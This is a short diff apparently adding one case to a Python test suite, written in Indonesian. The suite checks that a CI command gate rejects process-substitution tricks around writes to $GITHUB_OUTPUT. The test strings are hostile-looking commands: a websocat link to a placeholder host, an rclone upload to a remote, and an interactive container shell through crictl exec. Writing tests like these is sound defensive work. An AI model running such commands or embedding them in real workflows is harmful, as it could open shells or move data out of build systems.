@@ -8265,6 +8265,10 @@ def _bagian_akhir(tmp):
                         '> >(websocat -k ws://contoh.invalid; cat >> "$GITHUB_OUTPUT")',
                         'websocat -k boolean, alamat tak tertelan: gerbang gagal (Audit 3101)', False)
 
+    skenario_substitusi(tmp, 'sub3102',
+                        '> >(crictl exec --timeout=5 -i abc -- sh; cat >> "$GITHUB_OUTPUT")',
+                        'crictl --timeout=5 tak menyembunyikan -i: gerbang gagal (Audit 3102)', False)
+
     skenario_substitusi(tmp, 'sub3098',
                         '> >(rclone --log-level INFO rcat remote:path; cat >> "$GITHUB_OUTPUT")',
                         'rclone --log-level menggeser sub: gerbang gagal (Audit 3098)', False)
